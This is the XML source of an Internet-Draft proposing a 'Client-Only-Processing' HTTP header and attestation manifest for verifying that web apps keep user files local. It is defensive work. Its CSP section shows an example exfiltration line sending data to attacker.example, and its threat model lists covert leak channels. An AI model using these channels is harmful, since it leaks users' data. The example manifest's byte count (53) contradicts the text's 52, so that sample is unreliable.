@@ -1,0 +1,245 @@
+<?xml version="1.0" encoding="utf-8"?>
+<rfc xmlns:xi="http://www.w3.org/2001/XInclude"
+     version="3"
+     category="info"
+     docName="draft-ayoub-http-client-only-processing-01"
+     ipr="trust200902"
+     submissionType="IETF"
+     consensus="false"
+     sortRefs="true"
+     symRefs="true"
+     tocInclude="true"
+     xml:lang="en">
+
+  <front>
+    <title abbrev="Client-Only-Processing Header">The Client-Only-Processing HTTP Response Header Field for Auditable Client-Side Web Applications</title>
+    <seriesInfo name="Internet-Draft" value="draft-ayoub-http-client-only-processing-01"/>
+
+    <author fullname="Islam Ayoub" initials="I." surname="Ayoub">
+      <organization>Utilvo</organization>
+      <address>
+        <email>info@utilvo.com</email>
+        <uri>https://utilvo.com</uri>
+      </address>
+    </author>
+
+    <date year="2026" month="December" day="7"/>
+    <area>Web and Internet Transport</area>
+    <workgroup>Individual Submission</workgroup>
+    <keyword>HTTP</keyword>
+    <keyword>Structured Fields</keyword>
+    <keyword>Privacy</keyword>
+    <keyword>WebAssembly</keyword>
+    <keyword>CSP</keyword>
+
+    <abstract>
+      <t>
+        Modern web applications increasingly execute document, media, cryptographic, and computational workloads inside the user agent using WebAssembly, Web Workers, and WebGPU without transmitting user-supplied files to remote servers. However, HTTP currently lacks a machine-readable response header allowing an origin to publish an auditable declaration of client-only payload handling that automated verifiers and browser extensions can cross-check against accompanying transport and Content Security Policy (CSP) constraints.
+      </t>
+      <t>
+        This individual Internet-Draft specifies the proposed <tt>Client-Only-Processing</tt> HTTP response header field—encoded using the RFC 9651 Structured Field Dictionary syntax—together with an optional <tt>/.well-known/client-only-processing.json</tt> artifact manifest and deterministic verification rules. Crucially, RFC 9651 defines only the wire syntax, and the presence of the header alone is an unverified self-declaration that does not constitute proof of non-upload; it becomes meaningful only when independently audited against CSP directives, caching consistency, runtime egress channels, and cryptographic artifact digests.
+      </t>
+    </abstract>
+  </front>
+
+  <middle>
+    <section anchor="introduction">
+      <name>Introduction</name>
+      <t>
+        Browser-based file utilities have historically uploaded user files to server-side worker fleets, introducing data-retention, third-party custody, and server-side parser attack surfaces. WebAssembly <xref target="W3C-WASM"/> and isolated Web Workers now enable stateless document and media operations to execute exclusively in local client memory <xref target="AYOUB-2026"/>.
+      </t>
+      <t>
+        Yet end users and enterprise auditors cannot easily tell whether a web application genuinely processes files locally or silently exfiltrates bytes over <tt>fetch()</tt>, <tt>XMLHttpRequest</tt>, <tt>Navigator.sendBeacon()</tt>, WebSockets, subresource URLs (<tt>&lt;img&gt;</tt>, CSS <tt>url()</tt>, <tt>&lt;video&gt;</tt>), form/top-level navigations, or WebRTC ICE/STUN lookups.
+      </t>
+      <t>
+        <strong>Scope and Non-Goals:</strong> This document is an Individual Internet-Draft and does not represent an IETF consensus standard or endorsement. Furthermore, an HTTP response header emitted by an origin server is strictly a <em>self-issued declaration</em>, never standalone cryptographic proof that no data leaves the device. Its purpose is to make client-local claims explicit, falsifiable, and machine-auditable against enforceable browser controls and runtime telemetry.
+      </t>
+    </section>
+
+    <section anchor="conventions">
+      <name>Conventions and Definitions</name>
+      <t>
+        The key words "<bcp14>MUST</bcp14>", "<bcp14>MUST NOT</bcp14>", "<bcp14>REQUIRED</bcp14>", "<bcp14>SHALL</bcp14>", "<bcp14>SHALL NOT</bcp14>", "<bcp14>SHOULD</bcp14>", "<bcp14>SHOULD NOT</bcp14>", "<bcp14>RECOMMENDED</bcp14>", "<bcp14>NOT RECOMMENDED</bcp14>", "<bcp14>MAY</bcp14>", and "<bcp14>OPTIONAL</bcp14>" in this document are to be interpreted as described in BCP 14 <xref target="RFC2119"/> <xref target="RFC8174"/> when, and only when, they appear in all capitals, as shown here.
+      </t>
+      <t>
+        This specification relies on Structured Fields <xref target="RFC9651"/>, HTTP Semantics <xref target="RFC9110"/>, HTTP Caching <xref target="RFC9111"/>, and Well-Known URIs <xref target="RFC8615"/>.
+      </t>
+      <dl>
+        <dt>User Payload:</dt>
+        <dd>Any file, byte stream, clipboard buffer, media capture, or form input supplied locally by the end user into a browsing context after initial document load.</dd>
+        <dt>Client-Only Declaration:</dt>
+        <dd>An origin's falsifiable assertion that no raw, partial, or derived bytes of a User Payload are transmitted over any network channel initiated by the declared document or its workers.</dd>
+      </dl>
+    </section>
+
+    <section anchor="header-definition">
+      <name>The Client-Only-Processing HTTP Response Header Field</name>
+      <t>
+        The <tt>Client-Only-Processing</tt> HTTP response header field is an <xref target="RFC9651"/> Dictionary sent on individual HTML document responses. Its declaration is scoped strictly to the specific representation on which it is delivered, not globally to the origin.
+      </t>
+      <sourcecode type="abnf"><![CDATA[
+Client-Only-Processing = sf-dictionary
+]]></sourcecode>
+
+      <section anchor="dictionary-members">
+        <name>Defined Dictionary Keys</name>
+        <t>Unrecognized keys <bcp14>MUST</bcp14> be ignored per <xref target="RFC9651"/>.</t>
+        <dl>
+          <dt><tt>mode</tt> (Token, <bcp14>REQUIRED</bcp14>):</dt>
+          <dd>
+            <ul>
+              <li><tt>strict</tt>: After initial static assets load, effective CSP MUST prohibit dynamic network egress (<tt>connect-src 'none'</tt>, <tt>form-action 'none'</tt>, restrictive <tt>img-src</tt>/<tt>media-src</tt>/<tt>frame-src</tt>/<tt>object-src</tt>).</li>
+              <li><tt>static-fetch</tt>: Outbound requests are restricted to idempotent <tt>GET</tt>/<tt>HEAD</tt> loads of immutable static runtime assets enumerated in the manifest, with no User Payload bytes in URLs, headers, or bodies.</li>
+            </ul>
+          </dd>
+          <dt><tt>egress</tt> (Token, <bcp14>OPTIONAL</bcp14>):</dt>
+          <dd>Permitted egress scope: <tt>none</tt> (default for <tt>strict</tt>) or <tt>same-origin-static</tt>.</dd>
+          <dt><tt>sri</tt> (Boolean, <bcp14>OPTIONAL</bcp14>):</dt>
+          <dd>When <tt>?1</tt>, asserts that script and WebAssembly artifacts match cryptographic digests pinned via Subresource Integrity <xref target="W3C-SRI"/> and the attestation manifest.</dd>
+          <dt><tt>isolated</tt> (Boolean, <bcp14>OPTIONAL</bcp14>):</dt>
+          <dd>When <tt>?1</tt>, asserts cross-origin isolation (<tt>Cross-Origin-Opener-Policy: same-origin</tt> and <tt>Cross-Origin-Embedder-Policy: require-corp</tt>).</dd>
+          <dt><tt>manifest</tt> (String, <bcp14>OPTIONAL</bcp14>):</dt>
+          <dd>A root-relative path starting with <tt>"/.well-known/"</tt> referencing the attestation manifest (<xref target="well-known"/>).</dd>
+          <dt><tt>v</tt> (Integer, <bcp14>OPTIONAL</bcp14>):</dt>
+          <dd>Specification profile version (currently <tt>1</tt>).</dd>
+        </dl>
+      </section>
+
+      <section anchor="header-example">
+        <name>Example Compliant HTTP Response</name>
+        <sourcecode type="http-message"><![CDATA[
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Cache-Control: public, max-age=300, must-revalidate
+ETag: "cop-doc-20261207-v1"
+Client-Only-Processing: mode=strict, egress=none, sri=?1,
+  isolated=?1, manifest="/.well-known/client-only-processing.json",
+  v=1
+Content-Security-Policy: default-src 'self'; connect-src 'none';
+  img-src 'self' data: blob:; media-src 'self' blob:;
+  form-action 'none'; frame-src 'none'; object-src 'none';
+  base-uri 'none'
+Cross-Origin-Opener-Policy: same-origin
+Cross-Origin-Embedder-Policy: require-corp
+]]></sourcecode>
+      </section>
+
+      <section anchor="caching-semantics">
+        <name>Intermediary Proxies, CDNs, and HTTP Caching Semantics</name>
+        <t>
+          Because <tt>Client-Only-Processing</tt> applies to a specific HTML representation and its companion CSP headers, HTTP caches and CDNs <xref target="RFC9111"/> <bcp14>MUST NOT</bcp14> strip or modify either <tt>Client-Only-Processing</tt> or <tt>Content-Security-Policy</tt> independently when storing or serving cached responses.
+        </t>
+        <t>
+          <strong>Preventing Manifest Version Drift Across CDN Edges:</strong> If a CDN caches an HTML page referencing <tt>/static/wasm/sample-inspector.wasm</tt> while serving a newer manifest (or vice versa), digest verification will fail spuriously. Deployments <bcp14>SHOULD</bcp14> reference content-addressed immutable asset URLs (e.g., <tt>/static/wasm/sample-inspector.{hash}.wasm</tt>) with <tt>Cache-Control: public, max-age=31536000, immutable</tt>, and serve <tt>/.well-known/client-only-processing.json</tt> with an <tt>ETag</tt> and short revalidation window (<tt>must-revalidate</tt>) so cached responses remain atomically consistent during rollouts.
+        </t>
+      </section>
+    </section>
+
+    <section anchor="verification">
+      <name>Verification Procedure and CSP Boundaries</name>
+      <t>
+        A verifier MUST treat <tt>Client-Only-Processing</tt> as <em>unverified</em> until all mandatory transport, CSP, isolation, and manifest checks pass.
+      </t>
+
+      <section anchor="csp-boundaries">
+        <name>What CSP Can Enforce vs. What CSP Cannot Guarantee Alone</name>
+        <t>
+          Content Security Policy Level 3 <xref target="W3C-CSP3"/> provides necessary transport guardrails but does not close every browser exfiltration vector:
+        </t>
+        <ul>
+          <li><strong>Enforceable by CSP:</strong> Blocking <tt>fetch()</tt>, <tt>XMLHttpRequest</tt>, <tt>sendBeacon()</tt>, WebSockets, and EventSource (<tt>connect-src 'none'</tt>); blocking form submissions (<tt>form-action 'none'</tt>); restricting dynamic subresource URL leaks via images, media, frames, and plugins (<tt>img-src 'self' data: blob:</tt>, <tt>media-src 'self' blob:</tt>, <tt>frame-src 'none'</tt>, <tt>object-src 'none'</tt>).</li>
+          <li><strong>NOT Guaranteed by CSP Alone:</strong> Top-level navigations initiated by script (<tt>window.location = "https://attacker.example/?d=..."</tt>) or user-clicked links (<tt>&lt;a href&gt;</tt> / <tt>ping</tt>), because <tt>navigate-to</tt> lacks universal browser enforcement; WebRTC ICE/STUN UDP and DNS candidate exfiltration where engines do not bind <tt>RTCPeerConnection</tt> to <tt>connect-src</tt>; speculative DNS prefetching (<tt>&lt;link rel="dns-prefetch"&gt;</tt>); timing side channels; and privileged browser extensions operating outside page CSP.</li>
+        </ul>
+        <t>
+          Accordingly, conforming verifiers MUST present successful validation as <em>policy-verified within browser CSP boundaries</em> and MUST surface remaining unverified channels unless runtime network/API interception confirms zero egress.
+        </t>
+      </section>
+    </section>
+
+    <section anchor="well-known">
+      <name>Well-Known Attestation Manifest and Cryptographic Binding</name>
+      <t>
+        An origin <bcp14>MAY</bcp14> publish <tt>/.well-known/client-only-processing.json</tt> (<tt>application/json</tt>, HTTPS only) enumerating exact byte lengths and SHA-256 digests of every executed script and WebAssembly module. To verify binding, an auditor fetches the actual artifact bytes loaded by the document, computes <tt>SHA-256(bytes)</tt>, and confirms equality with both the manifest entry and any DOM <tt>integrity</tt> attribute.
+      </t>
+      <t>
+        Verifiers <bcp14>MUST</bcp14> reject placeholder empty-input digests (specifically <tt>47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU=</tt>, which is <tt>SHA-256("")</tt>). The example below uses the real computed SHA-256 digest of the minimal valid 52-byte WebAssembly test module <tt>examples/sample-inspector.wasm</tt> included in the companion reference validator repository:
+      </t>
+      <sourcecode type="json"><![CDATA[
+{
+  "version": 1,
+  "default_mode": "strict",
+  "zero_payload_retention": true,
+  "manifest_etag": "cop-manifest-20261207-v1",
+  "routes": [
+    {
+      "path_prefix": "/pdf-tools/",
+      "mode": "strict",
+      "egress": "none",
+      "artifacts": [
+        {
+          "url": "/static/wasm/sample-inspector.wasm",
+          "alg": "sha-256",
+          "digest": "ZfTIsFUZdMbBtQAxcD2H4e8RJn6qNahe06TEB4CBAuI=",
+          "bytes": 53
+        }
+      ]
+    }
+  ]
+}
+]]></sourcecode>
+    </section>
+
+    <section anchor="security-considerations">
+      <name>Security Considerations and Expanded Threat Model</name>
+      <t>
+        Per <xref target="RFC3552"/>, implementers and auditors MUST evaluate all covert egress paths beyond <tt>fetch()</tt>:
+      </t>
+      <ul>
+        <li><strong>Header-Policy Mismatch:</strong> A misconfigured or deceptive origin asserting <tt>mode=strict</tt> without matching CSP directives MUST be flagged as <tt>unverified</tt>.</li>
+        <li><strong>Subresource &amp; Media URL Exfiltration:</strong> Dynamic <tt>&lt;img src&gt;</tt>, CSS <tt>background-image: url(...)</tt>, <tt>&lt;video&gt;</tt>/<tt>&lt;audio&gt;</tt>, and <tt>&lt;link rel="prefetch"&gt;</tt> can encode payload fragments in query strings unless restricted to <tt>'self' data: blob:</tt>.</li>
+        <li><strong>Navigation &amp; Form Exfiltration:</strong> Scripted top-level redirects (<tt>window.location</tt>), <tt>window.open()</tt>, <tt>&lt;a ping&gt;</tt>, and <tt>&lt;form action&gt;</tt> can transmit data outside <tt>connect-src</tt>.</li>
+        <li><strong>WebRTC &amp; DNS Covert Channels:</strong> <tt>RTCPeerConnection</tt> with attacker-controlled STUN/TURN hostnames can exfiltrate data via DNS queries or UDP binding packets independently of HTTP fetch policies.</li>
+        <li><strong>Origin Equivocation &amp; CDN Drift:</strong> An origin can serve audited bundles to scanners and modified scripts to targeted users; manifest transparency logs and content-addressed asset URLs mitigate silent swapping.</li>
+        <li><strong>Privileged Browser Extensions:</strong> Extensions with host permissions operate outside document CSP and are explicitly out of scope of origin-issued declarations.</li>
+      </ul>
+    </section>
+
+    <section anchor="privacy-considerations">
+      <name>Privacy Considerations</name>
+      <t>
+        Per <xref target="RFC6973"/>, local execution prevents server-side file content collection, while initial HTTP transport metadata (client IP, TLS parameters, route URL, and User-Agent) remains observable to the origin during shell retrieval.
+      </t>
+    </section>
+
+    <section anchor="iana-considerations">
+      <name>IANA Considerations</name>
+      <t>
+        This document requests provisional registration of the <tt>Client-Only-Processing</tt> HTTP Field Name (Structured Type: Dictionary) and the <tt>client-only-processing.json</tt> Well-Known URI suffix per <xref target="RFC9110"/> and <xref target="RFC8615"/>.
+      </t>
+    </section>
+  </middle>
+
+  <back>
+    <references>
+      <name>References</name>
+      <references>
+        <name>Normative References</name>
+        <reference anchor="RFC2119" target="https://www.rfc-editor.org/info/rfc2119"><front><title>Key words for use in RFCs to Indicate Requirement Levels</title><author fullname="S. Bradner" initials="S." surname="Bradner"/><date month="March" year="1997"/></front><seriesInfo name="BCP" value="14"/><seriesInfo name="RFC" value="2119"/></reference>
+        <reference anchor="RFC8174" target="https://www.rfc-editor.org/info/rfc8174"><front><title>Ambiguity of Uppercase vs Lowercase in RFC 2119 Key Words</title><author fullname="B. Leiba" initials="B." surname="Leiba"/><date month="May" year="2017"/></front><seriesInfo name="BCP" value="14"/><seriesInfo name="RFC" value="8174"/></reference>
+        <reference anchor="RFC8615" target="https://www.rfc-editor.org/info/rfc8615"><front><title>Well-Known Uniform Resource Identifiers (URIs)</title><author fullname="M. Nottingham" initials="M." surname="Nottingham"/><date month="May" year="2019"/></front><seriesInfo name="RFC" value="8615"/></reference>
+        <reference anchor="RFC9110" target="https://www.rfc-editor.org/info/rfc9110"><front><title>HTTP Semantics</title><author fullname="R. Fielding" initials="R." surname="Fielding" role="editor"/><author fullname="M. Nottingham" initials="M." surname="Nottingham" role="editor"/><author fullname="J. Reschke" initials="J." surname="Reschke" role="editor"/><date month="June" year="2022"/></front><seriesInfo name="STD" value="97"/><seriesInfo name="RFC" value="9110"/></reference>
+        <reference anchor="RFC9111" target="https://www.rfc-editor.org/info/rfc9111"><front><title>HTTP Caching</title><author fullname="R. Fielding" initials="R." surname="Fielding" role="editor"/><author fullname="M. Nottingham" initials="M." surname="Nottingham" role="editor"/><author fullname="J. Reschke" initials="J." surname="Reschke" role="editor"/><date month="June" year="2022"/></front><seriesInfo name="STD" value="98"/><seriesInfo name="RFC" value="9111"/></reference>
+        <reference anchor="RFC9651" target="https://www.rfc-editor.org/info/rfc9651"><front><title>Structured Field Values for HTTP</title><author fullname="M. Nottingham" initials="M." surname="Nottingham"/><author fullname="P-H. Kamp" initials="P-H." surname="Kamp"/><date month="September" year="2024"/></front><seriesInfo name="RFC" value="9651"/></reference>
+        <reference anchor="W3C-CSP3" target="https://www.w3.org/TR/CSP3/"><front><title>Content Security Policy Level 3</title><author fullname="M. West" initials="M." surname="West"/><author fullname="A. Sartori" initials="A." surname="Sartori"/><date year="2024"/></front><seriesInfo name="W3C Working Draft" value="CSP3"/></reference>
+        <reference anchor="W3C-SRI" target="https://www.w3.org/TR/SRI/"><front><title>Subresource Integrity</title><author fullname="D. Akhawe" initials="D." surname="Akhawe"/><date month="June" year="2016"/></front><seriesInfo name="W3C Recommendation" value="SRI"/></reference>
+      </references>
+      <references>
+        <name>Informative References</name>
+        <reference anchor="RFC3552" target="https://www.rfc-editor.org/info/rfc3552"><front><title>Guidelines for Writing RFC Text on Security Considerations</title><author fullname="E. Rescorla" initials="E." surname="Rescorla"/><author fullname="B. Korver" initials="B." surname="Korver"/><date month="July" year="2003"/></front><seriesInfo name="BCP" value="72"/><seriesInfo name="RFC" value="3552"/></reference>
+        <reference anchor="RFC6973" target="https://www.rfc-editor.org/info/rfc6973"><front><title>Privacy Considerations for Internet Protocols</title><author fullname="A. Cooper" initials="A." surname="Cooper"/><date month="July" year="2013"/></front><seriesInfo name="RFC" value="6973"/></reference>
+        <reference anchor="W3C-WASM" target="https://www.w3.org/TR/wasm-core-2/"><front><title>WebAssembly Core Specification Version 2.0</title><author fullname="A. Rossberg" initials="A." surname="Rossberg" role="editor"/><date year="2024"/></front><seriesInfo name="W3C Working Draft" value="wasm-core-2"/></reference>
+        <reference anchor="AYOUB-2026" target="https://utilvo.com/research/verifiable-client-side-processing"><front><title>Verifiable Client-Side Processing: A Proposal for HTTP-Based Privacy Attestation</title><author fullname="I. Ayoub" initials="I." surname="Ayoub"><organization>Utilvo</organization></author><date year="2026"/></front></reference>
+      </references>
+    </references>
+  </back>
+</rfc>
